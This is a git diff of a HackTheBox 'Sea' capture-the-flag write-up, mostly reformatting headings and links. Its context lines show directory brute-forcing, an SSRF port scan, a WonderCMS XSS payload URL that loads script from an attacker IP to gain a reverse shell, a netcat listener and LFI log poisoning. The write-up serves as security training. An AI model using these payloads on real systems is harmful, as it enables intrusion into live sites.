@@ -1,23 +1,9 @@
 ---
 description: >-
-  Sea HackTheBox Easy Linux machine writeup covering Wonder CMS Exploitation, CSRF
-  Vulnerability, (XSS to RCE), Port Forwarding, with practical enumeration, exploitation,
-  foothold, and privilege escalation notes.
+  Sea HackTheBox Easy Linux machine writeup covering Wonder CMS Exploitation,
+  CSRF Vulnerability, (XSS to RCE), Port Forwarding, with practical enumeration,
+  exploitation, foothold, and privilege escalat
 icon: linux
-tags:
-  - ctf-writeup
-  - hackthebox
-  - hackthebox-machine
-  - linux
-  - easy
-  - sea
-  - wonder-cms-exploitation
-  - csrf-vulnerability
-  - xss-to-rce
-  - port-forwarding
-  - lfi-rce-log-poisoning-vulnerability
-  - penetration-testing
-  - privilege-escalation
 layout:
   width: default
   title:
@@ -36,9 +22,24 @@ layout:
     visible: false
   actions:
     visible: true
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - linux
+  - easy
+  - sea
+  - wonder-cms-exploitation
+  - csrf-vulnerability
+  - xss-to-rce
+  - port-forwarding
+  - lfi-rce-log-poisoning-vulnerability
+  - penetration-testing
+  - privilege-escalation
 ---
 
 # Sea HackTheBox Writeup
+
 {% embed url="https://app.hackthebox.com/machines/Sea" %}
 
 {% hint style="warning" %}
@@ -101,13 +102,11 @@ To resolve domain names into IP addresses via DNS, insert the domain name associ
 
 <figure><img src="../../../.gitbook/assets/image (1390).png" alt=""><figcaption></figcaption></figure>
 
-**Checking communications between the server and the site:**/
-We found a part of the site dedicated to contacts. We check if the server is sending frames to this site.
+**Checking communications between the server and the site:**/ We found a part of the site dedicated to contacts. We check if the server is sending frames to this site.
 
 <figure><img src="../../../.gitbook/assets/image (1392).png" alt=""><figcaption></figcaption></figure>
 
-**Reception of a frame on our web server:**/
-To capture this frame, we set up a simple HTTP server with Python:
+**Reception of a frame on our web server:**/ To capture this frame, we set up a simple HTTP server with Python:
 
 ```bash
 python3 -m http.server 555
@@ -115,10 +114,9 @@ python3 -m http.server 555
 
 <figure><img src="../../../.gitbook/assets/image (1391).png" alt=""><figcaption></figcaption></figure>
 
-**Intercepting the request with** [burpsuite ](../../../hacking-tools/web/burpsuite.md)**:**/
-We intercept the request with Burp Suite to analyze the communications.
+**Intercepting the request with** [burpsuite ](../../../hacking-tools/web/burpsuite.md)**:**/ We intercept the request with Burp Suite to analyze the communications.
 
-## **Possible** [**SSRF**](../../../web/ssrf)**:**
+## **Possible** [**SSRF**](../../../web/ssrf/)**:**
 
 #### We attempt to list internal services using an SSRF attack, by modifying the query parameter:
 
@@ -128,22 +126,19 @@ We intercept the request with Burp Suite to analyze the communications.
 
 <figure><img src="../../../.gitbook/assets/image (1393).png" alt=""><figcaption></figcaption></figure>
 
-**Discovery of internal ports with Intruder:**/
-We use Burp Suite Intruder to perform a brute force attack and discover open internal ports.
+**Discovery of internal ports with Intruder:**/ We use Burp Suite Intruder to perform a brute force attack and discover open internal ports.
 
 <figure><img src="../../../.gitbook/assets/image (1394).png" alt="" width="563"><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1395).png" alt=""><figcaption></figcaption></figure>
 
-**Filtering responses:**/
-We filter responses based on their size to identify which ones are relevant but all are the same.
+**Filtering responses:**/ We filter responses based on their size to identify which ones are relevant but all are the same.
 
 <figure><img src="../../../.gitbook/assets/image (1396).png" alt=""><figcaption></figcaption></figure>
 
-## WonderCMS Vulnerability ([CSRF](../../../web-vulnerabilities/owasp-top-10-vulnerabilities/vulnerability-cross-site-request-forgery-csrf)): (XSS to RCE) <a href="#wondercms-vulnerability" id="wondercms-vulnerability"></a>
+## WonderCMS Vulnerability ([CSRF](../../../web-vulnerabilities/owasp-top-10-vulnerabilities/vulnerability-cross-site-request-forgery-csrf/)): (XSS to RCE) <a href="#wondercms-vulnerability" id="wondercms-vulnerability"></a>
 
-**Directory search:**/
-We use Gobuster to search directories on the site:
+**Directory search:**/ We use Gobuster to search directories on the site:
 
 ```bash
 gobuster dir -u http://sea.htb/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
@@ -153,8 +148,7 @@ This returns us the **/themes** directory with a 301 redirect code.
 
 <figure><img src="../../../.gitbook/assets/image (1397).png" alt=""><figcaption></figcaption></figure>
 
-**Exploring the themes directory:**/
-We continue the search by adding the discovered path to the URL and exploring the **/themes** directory
+**Exploring the themes directory:**/ We continue the search by adding the discovered path to the URL and exploring the **/themes** directory
 
 ```bash
 gobuster dir -u http://sea.htb/themes/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
@@ -164,8 +158,7 @@ We find the **/bike** subdirectory.
 
 <figure><img src="../../../.gitbook/assets/image (1398).png" alt=""><figcaption></figcaption></figure>
 
-**Filtering by File Extensions:**/
-We use _ffuf_ to filter files with certain extensions (php, html, png, etc.) in the **/bike** directory:
+**Filtering by File Extensions:**/ We use _ffuf_ to filter files with certain extensions (php, html, png, etc.) in the **/bike** directory:
 
 ```bash
 ffuf -c -w /usr/share/SecLists/Discovery/Web-Content/quickhits.txt -u "http://sea.htb/themes/bike/FUZZ" -t 200 -fc 403
@@ -183,8 +176,7 @@ While searching for vulnerabilities related to this CMS, we discovered a flaw al
 
 {% embed url="https://github.com/prodigiousMind/CVE-2023-41425?tab=readme-ov-file" %}
 
-**JavaScript code to get a shell:**/
-The following JavaScript code downloads a malicious ZIP file containing a reverse shell script and then executes it on the server:
+**JavaScript code to get a shell:**/ The following JavaScript code downloads a malicious ZIP file containing a reverse shell script and then executes it on the server:
 
 ```javascript
 // the server has some issue resolving domain name with JavaScript
@@ -250,8 +242,7 @@ http://sea.htb/index.php?page=loginURL?"></form><script+src="http://10.10.14.89:
 
 <figure><img src="../../../.gitbook/assets/image (2268).png" alt=""><figcaption></figcaption></figure>
 
-**Listening with Netcat:**/
-We listen on port 4444:
+**Listening with Netcat:**/ We listen on port 4444:
 
 ```bash
 nc -nlvp 4444
@@ -343,7 +334,7 @@ This file can only be opened by the user `root`.
 
 <figure><img src="../../../.gitbook/assets/image (1384).png" alt=""><figcaption></figcaption></figure>
 
-### Vulnerability [(LFI - RCE) Log Poisoning](../../../web-vulnerabilities/owasp-top-10-vulnerabilities/vulnerability-local-file-inclusion-to-remote-code-execution-lfi-to-rce):
+### Vulnerability [(LFI - RCE) Log Poisoning](../../../web-vulnerabilities/owasp-top-10-vulnerabilities/vulnerability-local-file-inclusion-to-remote-code-execution-lfi-to-rce/):
 
 If we try to list a file like `/etc/passwd`, for example:
 
